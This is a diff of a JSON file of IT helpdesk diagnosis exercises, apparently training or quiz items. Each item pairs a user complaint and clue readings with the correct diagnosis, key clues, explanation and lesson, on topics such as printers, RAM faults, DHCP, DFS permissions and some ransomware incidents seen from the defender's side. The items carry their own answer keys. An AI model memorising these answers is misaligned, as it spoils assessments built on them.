-    "remote": "D:\\Accounts\\Company.qbw renamed Company.qbw.hdx. Every folder contains !!READ_ME!!.txt. Desktop wallpaper changed.",
-    "chg": "Router config: port forward TCP 3389 -> SRV01 added by a support vendor last year 'for the bookkeeper'.",
-    "res": "SRV01 disks healthy, 60% used."
+    "visual": "Jammed sheets are crumpled at the fuser exit, not at the tray. The fuser's exit rollers are worn smooth and one fuser drive gear has a chipped tooth.",
+    "symptom": "Panel: 'Jam in rear door area. Open rear door and remove all paper.' Users hear a grinding noise from the back just before each jam.",
+    "swap": "Freshly opened, dry paper from a different supplier: same jam in the same place.",
+    "others": "\"Every tray, every user.\""
    },
    "key": [
-    "logs",
-    "remote"
+    "visual",
+    "symptom"
    ],
-   "why": "RDP was exposed directly to the internet. An attacker guessed the administrator password overnight, deleted shadow copies and ran ransomware on the server. Disconnect it, remove the port forward, reset credentials, restore from offline backup, and give the bookkeeper a VPN.",
-   "lesson": "RDP open to the internet gets brute-forced. Thousands of 4625 type 10 logons followed by a 4624 means someone got in. Shadow copy deletion is a classic step before encryption.",
+   "why": "The worn fuser assembly (smooth exit rollers, chipped drive gear) no longer pulls the sheet through at the right speed, so the paper backs up and folds at the fuser exit.",
+   "lesson": "Find where the jam happens. Jams at the tray point to pickup/separation parts; jams at the fuser or exit point to the fuser assembly. Grinding just before a jam often means a damaged drive gear.",
    "topics": [
-    "Security",
-    "RDP",
-    "Incident response"
+    "Printers"
    ],
-   "near": {
-    "phish": "Nobody clicked anything: look at how the attacker logged on to the server."
-   },
-   "from": "Karen, Office Manager (small office)"
+   "set": "aplus"
   },
   {
    "id": "ap-0142",
@@ -12408,30 +12419,30 @@
    "from": "Sophie, IT Logistics"
   },
   {
-   "id": "ap-0146",
-   "dx": "paper_type",
-   "from": "Dispatch desk",
-   "subj": "Shipping labels: print rubs off, some wrap inside",
-   "body": "Address labels printed on our laser come out with print that wipes off with a thumb, and two label sheets wrapped round inside the printer last week. Invoices are fine.",
+   "id": "hd-0244",
+   "dx": "inode",
+   "subj": "build-agent-03: npm install failing with ENOSPC",
+   "body": "Jobs on build-agent-03 fail at the npm install step. Other agents fine. Disk usage graph for agent-03 shows 31%.",
    "c": {
-    "post": "Printer powers on, initialises and shows Ready.",
-    "bios": "Not applicable: this is a printer problem.",
-    "multimeter": "Printer power and outlet fine.",
-    "change": "\"IT rolled out a new printer driver on Monday.\"",
-    "visual": "The new driver's preset for the label tray: Paper Type 'Plain'. The old driver had 'Labels' saved.",
-    "swap": "Type set to 'Labels': print bonded, no wraps over 200 sheets."
+    "error": "npm ERR! code ENOSPC\nnpm ERR! syscall open\nnpm ERR! errno -28\nnpm ERR! nospc ENOSPC: no space left on device, open '/srv/ci/ws/web-portal_1187/node_modules/.staging/...'",
+    "res": "$ df -h /srv/ci\n/dev/sdb1  200G   62G  138G  31% /srv/ci\n$ df -i /srv/ci\n/dev/sdb1  13107200 13107200 0 100% /srv/ci",
+    "remote": "/srv/ci/ws holds 1,840 old job workspaces, each with its own node_modules (about 7,000 files each). Workspace clean-up plugin disabled since the CI upgrade.",
+    "svc": "Agent online, CPU and RAM normal."
    },
    "key": [
-    "change",
-    "visual"
+    "res",
+    "error"
    ],
-   "why": "The new driver dropped the saved Labels preset, so label sheets are printed with plain-paper settings: poor fusing and sheets wrapping.",
-   "lesson": "Driver redeployments can reset saved presets. Labels need the Labels setting, and only laser-rated label sheets should go through a laser printer.",
+   "why": "Old build workspaces, each with tens of thousands of small node_modules files, have used every inode on the volume. New files can't be created even though 138 GB is free. Delete old workspaces and re-enable workspace clean-up.",
+   "lesson": "ENOSPC with plenty of free space in df -h: check df -i. node_modules, caches and session folders are classic inode eaters.",
    "topics": [
-    "Printers",
-    "Laser"
+    "Linux",
+    "CI/CD"
    ],
-   "set": "aplus"
+   "near": {
+    "runaway_log": "No big log file here, and bytes are fine. What else does each new file need?"
+   },
+   "from": "CI/CD alert bot"
   },
   {
    "id": "hd-0254",
@@ -12698,35 +12709,31 @@
    "from": "Shop floor supervisor"
   },
   {
-   "id": "ap-0150",
-   "dx": "bootloader",
-   "from": "Shirin, Developer (personal PC)",
-   "subj": "Followed a 'faster startup' video, now stuck",
-   "body": "I watched a video about making Windows start faster and typed in a few commands it showed. Now the PC goes to a recovery screen every time instead of Windows.",
+   "id": "hd-0290",
+   "dx": "queue_paused",
+   "from": "Olga, Finance",
+   "subj": "Finance printer takes our jobs but nothing comes out",
+   "body": "None of us in finance can print to FIN-MFP1 since about 11. Jobs say 'Sent to printer' and then nothing. The printer's screen says Ready. Other printers work fine for us.",
    "c": {
-    "devmgr": "Not possible: the PC never gets as far as Windows.",
-    "eventvwr": "Not possible: the PC never gets as far as Windows.",
-    "taskmgr": "Not possible: the PC never gets as far as Windows.",
-    "msinfo": "Not possible: the PC never gets as far as Windows.",
-    "ipconfig": "Not possible: the PC never gets as far as Windows.",
-    "av": "Not possible: the PC never gets as far as Windows.",
-    "change": "\"One of the commands was bcdedit /delete with a long code in curly brackets. I copied it from the video.\"",
-    "post": "POST completes, then a blue Windows recovery screen instead of the sign-in screen, every time.",
-    "safemode": "WinRE Command Prompt: bcdedit /enum lists 'Windows Boot Manager' but no 'Windows Boot Loader' entry. C:\\Windows is intact.",
-    "bios": "SSD detected, SMART OK. Boot order: Windows Boot Manager first."
+    "svc": "PRINT01: Print Spooler running.\nGet-Printer -ComputerName PRINT01 -Name FIN-MFP1 | Format-List Name,PrinterStatus,JobCount\nName          : FIN-MFP1\nPrinterStatus : Paused\nJobCount      : 23",
+    "chg": "IT job log 10:50, S. Novak: 'Paused FIN-MFP1 queue on PRINT01 while the engineer replaced the drum.' No closing note.",
+    "ping": "FIN-MFP1 (10.60.1.40) replies; its web page shows Ready, no errors.",
+    "others": "\"Everyone in Finance. People printing to HR-MFP2 on the same server are fine.\""
    },
    "key": [
-    "change",
-    "safemode"
+    "svc",
+    "chg"
    ],
-   "why": "The pasted bcdedit command deleted the boot entry for Windows. Windows itself is intact, but the boot manager has no entry to start.",
-   "lesson": "bcdedit edits the boot menu itself: export a backup first (bcdedit /export) and never paste commands you don't understand. bcdboot C:\\Windows recreates the entry.",
+   "why": "A technician paused the server queue during maintenance and forgot to resume it. The spooler and the printer are fine; the queue simply holds every job. Resume the queue and the 23 jobs will print.",
+   "lesson": "Jobs pile up in one queue while the device is Ready and other queues on the same server print: check that queue's own state (Paused, Use Printer Offline) before restarting the spooler.",
    "topics": [
-    "Operating Systems",
-    "Boot process",
-    "Command line"
+    "Printing",
+    "Windows Server"
    ],
-   "set": "aplus"
+   "near": {
+    "spooler": "The spooler on PRINT01 is running and other queues on it print normally. Only one queue is holding its jobs.",
+    "printer_firmware": "The printer answers and reports Ready. It isn't getting anything because the server is holding the jobs."
+   }
   },
   {
    "id": "hd-0261",
@@ -12786,30 +12793,23 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0262",
-   "dx": "faulty_ram",
-   "subj": "Photos and ZIP archives come out corrupted after copying",
-   "body": "Some RAW files I copy from the card to the editing PC show stripes or won't open. ZIPs I make for clients fail a test. No blue screens, the PC seems fine otherwise.",
+   "id": "hd-0023",
+   "dx": "rogue_dhcp",
+   "from": "Several users, Floor 1",
+   "subj": "Some people on floor 1 have no network",
+   "body": "About half the people on floor 1 have no internet or drives. The other half are fine. Rebooting sometimes fixes it.",
    "c": {
-    "error": "7-Zip test of client archive: \"CRC Failed : IMG_4471.CR3\". Photoshop: \"Could not complete your request because the file appears to be from a camera model which is not supported...\" on files that opened the day before.",
-    "remote": "Copied the same 20 GB folder twice and compared hashes: 7 files differ between the two copies. On a colleague's PC both copies are identical. MemTest86 (USB boot), pass 1: 'Test 7 [Moving inversions, random pattern]' - 41 errors, all in the same address range.",
-    "res": "SSD SMART: no reallocated sectors, 0 CRC errors. NVMe health 98%.",
-    "chg": "Card reader replaced last month. No software changes.",
-    "others": "\"Same card works on the laptop.\""
+    "ipcfg": "Affected PC: IPv4 192.168.0.143, gateway 192.168.0.1, DHCP server 192.168.0.1, DNS 192.168.0.1.",
+    "change": "\"Marketing are running an event in the atrium, they brought their own Wi-Fi box.\"",
+    "svc": "DHCP01: scope healthy, 40% used. Switch: 192.168.0.1 seen on Gi1/0/40 (atrium), vendor 'TP-Link'.",
+    "ping": "Affected PC: 8.8.8.8 timeout. Gateway 192.168.0.1 replies."
    },
+   "why": "A consumer router plugged in on its LAN side is answering DHCP faster than the real server. Unplug it, then turn on DHCP snooping.",
    "key": [
-    "remote"
+    "ipcfg",
+    "svc"
    ],
-   "why": "A bad RAM module flips bits in data passing through memory, so copies and archives come out different each time. The disk is healthy; the memory test finds errors in one address range. Replace the faulty stick.",
-   "lesson": "Silent data corruption (different checksums on repeated copies) with a healthy disk points at RAM. Not every memory fault causes a blue screen.",
-   "topics": [
-    "Hardware",
-    "Data integrity"
-   ],
-   "near": {
-    "failed_disk": "SMART is clean, and the same file copied twice gives different results. What does every copy pass through?"
-   },
-   "from": "Mira, Photographer (Studio)"
+   "lesson": "Clients getting a strange range like 192.168.0.x from an unknown DHCP server: find the device on the switch and enable DHCP snooping."
   },
   {
    "id": "hd-0263",
@@ -12950,31 +12950,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0266",
-   "dx": "startup_apps",
-   "subj": "Old reception PC sounds like it's grinding after switching on",
-   "body": "Our reception PC is an older one with a normal hard drive. In the morning it makes a lot of noise and the light stays on for ages, can't open the booking system for ten minutes. Is the drive dying?",
+   "id": "hd-0342",
+   "dx": "queue_paused",
+   "from": "Peter, Sales",
+   "subj": "Office printer stuck 'offline' on my laptop only",
+   "body": "Since I worked from home last week, the office printer shows 'Offline' on my laptop and my jobs just sit there. Everybody else prints to it. I'm back at my desk, plugged in.",
    "c": {
-    "res": "First 10 min after sign-in: disk 100% active, queue length 8. Top disk users: OneDrive, an old 'PhotoSync' client, Adobe updater, two printer apps, a music player, the booking app's own updater. After 12 min: disk 3%.",
-    "logs": "SMART (CrystalDiskInfo): Health Good. Reallocated sectors 0, pending 0. No disk errors in System log.",
-    "remote": "Task Manager > Startup apps: 14 enabled, 7 with 'High' impact. Reception only uses the browser-based booking system and email.",
-    "change": "\"Different temps have installed things on it over the years.\""
+    "remote": "Printers & scanners > SALES-MFP > Open print queue: title 'SALES-MFP - Use Printer Offline'. Printer menu: 'Use Printer Offline' ticked. 3 documents waiting.",
+    "ping": "SALES-MFP (10.60.3.12) replies from Peter's laptop.",
+    "ipcfg": "10.30.3.71/24 from the office DHCP scope.",
+    "change": "\"At home it kept popping up that the office printer couldn't be found, so I clicked something in the printer window to make it stop.\""
    },
    "key": [
-    "res",
-    "remote"
+    "remote",
+    "change"
    ],
-   "why": "Fourteen startup programs all read from a slow mechanical disk at once. The drive is healthy; it's just saturated until they finish loading. Remove what reception doesn't need (and plan an SSD).",
-   "lesson": "A spinning disk at 100% only after start-up, with clean SMART, is load, not failure. Check SMART before replacing a 'noisy' drive.",
+   "why": "At home Peter ticked 'Use Printer Offline', which makes Windows hold every job for that printer locally, like a pause. It stays set when he's back in the office. Untick it and the waiting jobs print.",
+   "lesson": "'Offline' on one laptop while the printer works for others: open the queue and check the Printer menu for 'Use Printer Offline' or 'Pause Printing' before reinstalling anything.",
    "topics": [
-    "Windows",
-    "Performance",
-    "Hardware"
+    "Printing",
+    "Windows"
    ],
    "near": {
-    "failed_disk": "SMART is clean and the disk goes quiet once programs finish loading. What is it reading?"
-   },
-   "from": "Reception (shared PC)"
+    "printer_ip": "The printer answers on its usual address from his laptop. His own queue is holding the jobs."
+   }
   },
   {
    "id": "hd-0267",
@@ -13111,32 +13110,29 @@
    "from": "Abigail, Executive Assistant"
   },
   {
-   "id": "hd-0270",
-   "dx": "ssh_hostkey",
-   "subj": "Bank SFTP transfer failing since the weekend",
-   "body": "Our scheduled WinSCP upload of the payment file to the bank fails since Saturday. The bank says they moved to new servers at the weekend and sent a notice we probably ignored.",
+   "id": "ap-0170",
+   "dx": "display_cable",
+   "from": "Sasha, Remote worker",
+   "subj": "Home office screen flickers when I move my laptop",
+   "body": "At home my laptop connects to a big monitor with one cable from the side of the laptop. If I nudge the laptop the monitor flickers or goes dark. In the office it's fine.",
    "c": {
-    "error": "WinSCP log: \"Host key does not match the configured key 'ssh-ed25519 255 SHA256:Xq3...'!\" Connection closed.",
-    "remote": "Bank notice email (Thursday): 'SFTP platform migration on Saturday. New server fingerprint: ssh-ed25519 255 SHA256:Lk9...'. The fingerprint offered now matches the notice.",
-    "ad": "Service account for the job enabled; bank credentials not changed.",
-    "ping": "sftp.bank.example resolves to a new address; TCP 22 connects (Test-NetConnection: True).",
-    "logs": "Job history: last success Friday."
+    "visual": "User's own USB-C to DisplayPort cable: the USB-C plug end is bent and the overmould is cracked where the cable leaves the plug.",
+    "change": "\"It fell behind the desk a while ago and got caught in the drawer.\"",
+    "swap": "Office's USB-C to DisplayPort cable on the same laptop port and monitor: no flicker, even moving the laptop around. Sasha's cable on another laptop: flickers.",
+    "devmgr": "Display adapter working properly."
    },
    "key": [
-    "error",
-    "remote"
+    "visual",
+    "swap"
    ],
-   "why": "The bank's new SFTP servers present a new identity, and the script pins the old one with -hostkey, so WinSCP refuses to connect. The new fingerprint matches what the bank announced in advance. Update the pinned value in the script.",
-   "lesson": "Scripts that pin a server's SSH fingerprint break, safely, when the server moves. Update the pin only after checking the new value against a source you trust, like the provider's own notice.",
+   "why": "The cable is damaged at the plug, so moving it breaks the connection. The fault follows the cable to another laptop, so the laptop's port is fine.",
+   "lesson": "Test both ends: if the fault follows the cable to another device it's the cable; if it stays with the port, it's the port.",
    "topics": [
-    "SSH",
-    "SFTP",
-    "Automation"
+    "Hardware",
+    "Laptops",
+    "Displays"
    ],
-   "near": {
-    "firewall_rule": "TCP 22 connects fine. The client rejects the server's identity after connecting."
-   },
-   "from": "Mark, Integration Team"
+   "set": "aplus"
   },
   {
    "id": "ap-0156",
@@ -13243,32 +13239,111 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0273",
-   "dx": "startup_apps",
-   "subj": "Every morning my PC opens twenty things before I can work",
-   "body": "When I sign in, Excel opens about eight spreadsheets, some of them ask about updating links, plus Outlook, Teams and a couple of other programs. It's 10 minutes before I can do anything. My PA set some of it up to save time.",
+   "id": "hd-0280",
+   "dx": "dc_unreachable",
+   "subj": "New receptionist can't sign in, rest of us are OK-ish",
+   "body": "We had a short power cut at lunchtime. Everything came back on, but the new receptionist can't sign in to her PC and the rest of us can't open the patient-letters folder. The server cupboard is very quiet now.",
    "c": {
-    "remote": "shell:startup contains shortcuts to 9 Excel workbooks (several with external links to other workbooks on the finance share), plus Teams, Outlook, Power BI Desktop, a reporting tool and a PDF suite. Task Manager Startup: 13 enabled.",
-    "res": "After everything has loaded: CPU 5%, RAM 11 of 16 GB. SSD 50% free.",
-    "logs": "Diagnostics-Performance 100: Boot Duration 198,000 ms.",
-    "ping": "File share responds in 1 ms.",
-    "ad": "GPOs and logon script same as the rest of finance, finishing in a few seconds."
+    "svc": "DC01 (the only server: AD, DNS, file shares) powered off. UPS log: 'Battery test failed' last month; output dropped during the outage at 12:41. DC01 BIOS set to 'stay off' after power loss.",
+    "error": "New user: \"There are currently no logon servers available to service the logon request.\"",
+    "logs": "Workstations: NETLOGON 5719 after 12:45; Group Policy 1129: The processing of Group Policy failed because of lack of network connectivity to a domain controller.",
+    "ping": "Router and internet fine. 192.168.10.5 (DC01): Request timed out.",
+    "others": "\"The tills and card machines work.\""
    },
    "key": [
-    "remote",
-    "res"
+    "svc",
+    "ping"
    ],
-   "why": "Nine workbooks with external links, Power BI and several apps all launch from the Startup folder at sign-in, each loading data at the same time. Once loaded the PC is fine. Trim the Startup folder and open the heavy workbooks on demand.",
-   "lesson": "Check the user's Startup folder (shell:startup) as well as Task Manager. Files and shortcuts there run at every sign-in too.",
+   "why": "The single server (which is also the only DC and DNS) went off when the failed UPS battery couldn't cover the power cut, and it's set to stay off when power returns. Existing users sign in with cached credentials; a new user can't. Power it on, replace the UPS battery, and set it to restore power after an outage.",
+   "lesson": "'No logon servers' for everyone at once: check whether the DC is even running. A failed UPS battery only shows up during the power cut it was meant to cover.",
    "topics": [
-    "Windows",
-    "Excel",
-    "Performance"
+    "Active Directory",
+    "Small business",
+    "Power"
    ],
    "near": {
-    "hdb_gpo_logon": "Policy and scripts finish in seconds. What runs after the desktop appears?"
+    "trust_broken": "Trust problems hit one PC at a time. Here no machine can reach any DC."
    },
-   "from": "Gordon, Finance Director"
+   "from": "Lindsey, Practice Manager (dental clinic)"
+  },
+  {
+   "id": "ap-0159",
+   "dx": "browser_hijack",
+   "from": "Callum, Delivery driver",
+   "subj": "Full-screen ads pop up on my phone's home screen",
+   "body": "Adverts pop up full screen on my work phone even when I'm just on the home screen. Sometimes they open the browser to random shopping pages.",
+   "c": {
+    "change": "\"I installed a free torch app and a battery saver that someone sent me a link for.\"",
+    "visual": "Settings > Apps > Special app access > Display over other apps: 'Super Torch' allowed. 'Battery Saver Pro' is listed under Device admin apps.",
+    "safemode": "Android safe mode (third-party apps disabled): no ads for an hour.",
+    "av": "Mobile security scan: adware found in 'Super Torch'.",
+    "devmgr": "Not applicable on a phone."
+   },
+   "key": [
+    "visual",
+    "safemode"
+   ],
+   "why": "Sideloaded apps with overlay and device-admin rights are showing the ads. In safe mode, with third-party apps off, the ads stop.",
+   "lesson": "Ads outside apps on Android = an app with overlay or device admin rights. Safe mode isolates third-party apps; revoke admin rights, uninstall, and install only from the official store.",
+   "topics": [
+    "Security",
+    "Mobile Devices"
+   ],
+   "set": "aplus"
+  },
+  {
+   "id": "ap-0158",
+   "dx": "startup_apps",
+   "from": "Ines, Design agency (Mac)",
+   "subj": "MacBook spins the beach ball after login",
+   "body": "After I log in to my MacBook I get the spinning beach ball for a few minutes. Apps bounce in the Dock forever. Once it calms down it's fine.",
+   "c": {
+    "visual": "System Settings > General > Login Items: 14 apps under 'Open at Login', plus several more under 'Allow in the Background'.",
+    "taskmgr": "Activity Monitor (Task Manager is Windows-only): just after login, CPU and disk are dominated by two cloud drives, a font manager, three app updaters, chat, a screenshot tool and a VPN.",
+    "msinfo": "About This Mac: 16 GB memory, 512 GB SSD with 180 GB free.",
+    "safemode": "macOS Safe Mode (login items don't open automatically): desktop usable in about 20 seconds.",
+    "devmgr": "Not applicable on macOS.",
+    "eventvwr": "Not applicable on macOS."
+   },
+   "key": [
+    "visual",
+    "safemode"
+   ],
+   "why": "Too many login items open at once after sign-in. Safe Mode, which skips them, is fast, and there's plenty of memory and disk space.",
+   "lesson": "On macOS the startup list is System Settings > General > Login Items. Safe Mode skips login items, so it isolates them like a clean boot on Windows.",
+   "topics": [
+    "Operating Systems",
+    "macOS",
+    "Performance"
+   ],
+   "set": "aplus"
+  },
+  {
+   "id": "hd-0307",
+   "dx": "share_perms",
+   "from": "Paul, Engineering",
+   "subj": "Drawings folder works some days and not others",
+   "body": "Some mornings I can open \\\\corp.example\\eng\\drawings fine, other days it tells me I don't have permission. Same for Jo. Rebooting sometimes fixes it, sometimes breaks it.",
+   "c": {
+    "svc": "DFS folder \\\\corp.example\\eng\\drawings has two targets: \\\\FILES04\\drawings and \\\\FILES07\\drawings (added last week).\nFILES04 Get-SmbShareAccess: Everyone Allow Full\nFILES07 Get-SmbShareAccess: BUILTIN\\Administrators Allow Full\nNTFS on both: identical (replicated), CORP\\Eng-Staff Modify.",
+    "remote": "Folder Properties > DFS tab while failing: active target \\\\FILES07\\drawings. On a day it works: \\\\FILES04\\drawings.",
+    "ad": "Paul and Jo: members of CORP\\Eng-Staff, unchanged for a year.",
+    "chg": "CHG-3160: FILES07 added as a second DFS target for drawings, with DFS Replication."
+   },
+   "key": [
+    "svc",
+    "remote"
+   ],
+   "why": "The new DFS target's share was created granting only Administrators, while the old target allows Everyone at share level. Clients get referred to either server, so access depends on which one they picked at logon. Fix the share permissions on FILES07 to match.",
+   "lesson": "Intermittent 'access denied' through a DFS namespace: check which target the client is using (DFS tab) and compare share and NTFS permissions on every target. They must match.",
+   "topics": [
+    "File services",
+    "DFS"
+   ],
+   "near": {
+    "group_missing": "They're in Eng-Staff and NTFS grants it Modify on both servers. One server's share layer is different.",
+    "file_locked": "It isn't one file: the whole folder is refused, and only through one server."
+   }
   },
   {
    "id": "hd-0274",
@@ -13299,111 +13374,29 @@
    "from": "Priyanka, Data Scientist"
   },
   {
-   "id": "ap-0158",
-   "dx": "startup_apps",
-   "from": "Ines, Design agency (Mac)",
-   "subj": "MacBook spins the beach ball after login",
-   "body": "After I log in to my MacBook I get the spinning beach ball for a few minutes. Apps bounce in the Dock forever. Once it calms down it's fine.",
+   "id": "ap-0107",
+   "dx": "gpu_failing",
+   "from": "Reading room, Imaging department",
+   "subj": "Imaging PC reboots when 3D view opens",
+   "body": "The viewing workstation restarts by itself whenever we open the 3D reconstruction view. 2D images are fine. Facilities already replaced the power supply last month for the same thing.",
    "c": {
-    "visual": "System Settings > General > Login Items: 14 apps under 'Open at Login', plus several more under 'Allow in the Background'.",
-    "taskmgr": "Activity Monitor (Task Manager is Windows-only): just after login, CPU and disk are dominated by two cloud drives, a font manager, three app updaters, chat, a screenshot tool and a VPN.",
-    "msinfo": "About This Mac: 16 GB memory, 512 GB SSD with 180 GB free.",
-    "safemode": "macOS Safe Mode (login items don't open automatically): desktop usable in about 20 seconds.",
-    "devmgr": "Not applicable on macOS.",
-    "eventvwr": "Not applicable on macOS."
+    "eventvwr": "Kernel-Power 41 (critical): rebooted without cleanly shutting down, each within seconds of the 3D viewer starting. Twice: BugCheck 0x116 (VIDEO_TDR_FAILURE).",
+    "multimeter": "PSU (replaced last month, 750 W) tests good. The card needs at most 300 W.",
+    "bios": "CPU 45 °C. GPU fan spins.",
+    "swap": "Spare card of the same model: 3D view runs all afternoon. Original card in the bench PC: reboots as soon as a 3D benchmark starts."
    },
    "key": [
-    "visual",
-    "safemode"
+    "eventvwr",
+    "swap"
    ],
-   "why": "Too many login items open at once after sign-in. Safe Mode, which skips them, is fast, and there's plenty of memory and disk space.",
-   "lesson": "On macOS the startup list is System Settings > General > Login Items. Safe Mode skips login items, so it isolates them like a clean boot on Windows.",
-   "topics": [
-    "Operating Systems",
-    "macOS",
-    "Performance"
-   ],
-   "set": "aplus"
-  },
-  {
-   "id": "hd-0275",
-   "dx": "faulty_ram",
-   "subj": "One new PC fails imaging at a different step every time",
-   "body": "Out of a batch of 40 identical desktops, one keeps failing the build. Each attempt dies somewhere different: sometimes applying the image, sometimes installing Office. The other 39 went through first time.",
-   "c": {
-    "logs": "Task sequence failures on this PC: 'Failed to apply image: 0x80070570' (attempt 1), 'Office setup: hash mismatch on downloaded file' (attempt 2), 'Unexpected restart during driver install' (attempt 3).",
-    "remote": "MemTest86 from USB: pass 1 'Test 6 [Moving inversions, 64 bit pattern]' errors at addresses all within one DIMM. Swapping that DIMM with a module from a spare unit: build completes first time.",
-    "res": "SSD SMART clean. Disk self-test passed.",
-    "ping": "Same switch and deployment server as the other 39, all fine.",
-    "chg": "Same image, same task sequence for all 40."
-   },
-   "key": [
-    "remote",
-    "logs"
-   ],
-   "why": "A defective memory module corrupts data in flight, so file checks fail at random points (0x80070570 is 'file or directory is corrupted'). The rest of the batch and the network are fine, and swapping the DIMM fixes it. Return the module under warranty.",
-   "lesson": "Random, non-repeating failures on one machine of an identical batch point at that machine's hardware. Memory is the usual suspect when data checks (hashes, CRC) fail.",
+   "why": "The reboots start the moment the card is put under 3D load, a new PSU didn't help, and the fault follows the card into the bench PC. The graphics card has failed.",
+   "lesson": "When a part was already replaced and the fault stays, look at what else is under load when it happens. VIDEO_TDR_FAILURE (0x116) points at the graphics subsystem.",
    "topics": [
     "Hardware",
-    "Deployment"
-   ],
-   "near": {
-    "failed_disk": "The disk tests clean. The corruption happens before data ever reaches it."
-   },
-   "from": "Deployment engineer"
-  },
-  {
-   "id": "ap-0159",
-   "dx": "browser_hijack",
-   "from": "Callum, Delivery driver",
-   "subj": "Full-screen ads pop up on my phone's home screen",
-   "body": "Adverts pop up full screen on my work phone even when I'm just on the home screen. Sometimes they open the browser to random shopping pages.",
-   "c": {
-    "change": "\"I installed a free torch app and a battery saver that someone sent me a link for.\"",
-    "visual": "Settings > Apps > Special app access > Display over other apps: 'Super Torch' allowed. 'Battery Saver Pro' is listed under Device admin apps.",
-    "safemode": "Android safe mode (third-party apps disabled): no ads for an hour.",
-    "av": "Mobile security scan: adware found in 'Super Torch'.",
-    "devmgr": "Not applicable on a phone."
-   },
-   "key": [
-    "visual",
-    "safemode"
-   ],
-   "why": "Sideloaded apps with overlay and device-admin rights are showing the ads. In safe mode, with third-party apps off, the ads stop.",
-   "lesson": "Ads outside apps on Android = an app with overlay or device admin rights. Safe mode isolates third-party apps; revoke admin rights, uninstall, and install only from the official store.",
-   "topics": [
-    "Security",
-    "Mobile Devices"
+    "Video cards",
+    "Power"
    ],
    "set": "aplus"
-  },
-  {
-   "id": "hd-0276",
-   "dx": "ransomware",
-   "subj": "All VMs on esx02 and esx03 down, datastore looks strange",
-   "body": "At 04:00 monitoring went red for every VM on two hosts. vCenter shows them as inaccessible. The datastore browser shows the VM folders but the file names look wrong.",
-   "c": {
-    "remote": "Datastore DS-PROD01: *.vmdk and *.vmx files renamed with extra extension '.lk7'. Each VM folder has HOW_TO_RESTORE.txt. Host console welcome message (/etc/motd) replaced with a ransom text.",
-    "logs": "esx02/esx03 auth logs: SSH service enabled at 02:51 by root, login from 10.0.5.44 (ADMIN-JUMP01). ADMIN-JUMP01 shows an RDP login from an unknown external IP the day before.",
-    "res": "Storage array healthy, no disk errors. Datastore 64% used.",
-    "chg": "No maintenance scheduled.",
-    "svc": "esx01 (separate root password, SSH lockdown mode) unaffected."
-   },
-   "key": [
-    "remote",
-    "logs"
-   ],
-   "why": "An attacker who got into the admin jump host used root credentials to enable SSH on two ESXi hosts and ran ransomware against the datastore, renaming and encrypting the VM disk files. The storage hardware is fine. Isolate the hosts and jump box, and restore VMs from offline or immutable backups.",
-   "lesson": "Ransomware groups target hypervisors directly: one host compromise takes out every VM on it. Use lockdown mode, keep SSH off, use unique root passwords, and keep backups out of reach of the same admin credentials.",
-   "topics": [
-    "Security",
-    "VMware",
-    "Incident response"
-   ],
-   "near": {
-    "raid_degraded": "The array is healthy. Someone logged in to the hosts and rewrote the files."
-   },
-   "from": "Virtualisation on-call"
   },
   {
    "id": "hd-0277",
@@ -13539,32 +13532,32 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0280",
-   "dx": "dc_unreachable",
-   "subj": "New receptionist can't sign in, rest of us are OK-ish",
-   "body": "We had a short power cut at lunchtime. Everything came back on, but the new receptionist can't sign in to her PC and the rest of us can't open the patient-letters folder. The server cupboard is very quiet now.",
+   "id": "hd-0273",
+   "dx": "startup_apps",
+   "subj": "Every morning my PC opens twenty things before I can work",
+   "body": "When I sign in, Excel opens about eight spreadsheets, some of them ask about updating links, plus Outlook, Teams and a couple of other programs. It's 10 minutes before I can do anything. My PA set some of it up to save time.",
    "c": {
-    "svc": "DC01 (the only server: AD, DNS, file shares) powered off. UPS log: 'Battery test failed' last month; output dropped during the outage at 12:41. DC01 BIOS set to 'stay off' after power loss.",
-    "error": "New user: \"There are currently no logon servers available to service the logon request.\"",
-    "logs": "Workstations: NETLOGON 5719 after 12:45; Group Policy 1129: The processing of Group Policy failed because of lack of network connectivity to a domain controller.",
-    "ping": "Router and internet fine. 192.168.10.5 (DC01): Request timed out.",
-    "others": "\"The tills and card machines work.\""
+    "remote": "shell:startup contains shortcuts to 9 Excel workbooks (several with external links to other workbooks on the finance share), plus Teams, Outlook, Power BI Desktop, a reporting tool and a PDF suite. Task Manager Startup: 13 enabled.",
+    "res": "After everything has loaded: CPU 5%, RAM 11 of 16 GB. SSD 50% free.",
+    "logs": "Diagnostics-Performance 100: Boot Duration 198,000 ms.",
+    "ping": "File share responds in 1 ms.",
+    "ad": "GPOs and logon script same as the rest of finance, finishing in a few seconds."
    },
    "key": [
-    "svc",
-    "ping"
+    "remote",
+    "res"
    ],
-   "why": "The single server (which is also the only DC and DNS) went off when the failed UPS battery couldn't cover the power cut, and it's set to stay off when power returns. Existing users sign in with cached credentials; a new user can't. Power it on, replace the UPS battery, and set it to restore power after an outage.",
-   "lesson": "'No logon servers' for everyone at once: check whether the DC is even running. A failed UPS battery only shows up during the power cut it was meant to cover.",
+   "why": "Nine workbooks with external links, Power BI and several apps all launch from the Startup folder at sign-in, each loading data at the same time. Once loaded the PC is fine. Trim the Startup folder and open the heavy workbooks on demand.",
+   "lesson": "Check the user's Startup folder (shell:startup) as well as Task Manager. Files and shortcuts there run at every sign-in too.",
    "topics": [
-    "Active Directory",
-    "Small business",
-    "Power"
+    "Windows",
+    "Excel",
+    "Performance"
    ],
    "near": {
-    "trust_broken": "Trust problems hit one PC at a time. Here no machine can reach any DC."
+    "hdb_gpo_logon": "Policy and scripts finish in seconds. What runs after the desktop appears?"
    },
-   "from": "Lindsey, Practice Manager (dental clinic)"
+   "from": "Gordon, Finance Director"
   },
   {
    "id": "hd-0281",
@@ -13681,32 +13674,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0283",
-   "dx": "ransomware",
-   "subj": "FSRM blocked a user from writing files on the HR share",
-   "body": "Automated alert: File Server Resource Manager blocked user CORP\\dpatel from saving files on \\\\files02\\hr. Alert repeated 1,800 times in 3 minutes. Then the user's access was removed by the response script.",
+   "id": "hd-0212",
+   "dx": "file_locked",
+   "from": "Scheduled job alert (APP02)",
+   "subj": "Payroll export job failed at 02:00",
+   "body": "Job 'Payroll export to bank' on APP02 failed at 02:00 with exit code 1. It hasn't failed in 14 months. Payroll needs the file at the bank by 09:00.",
    "c": {
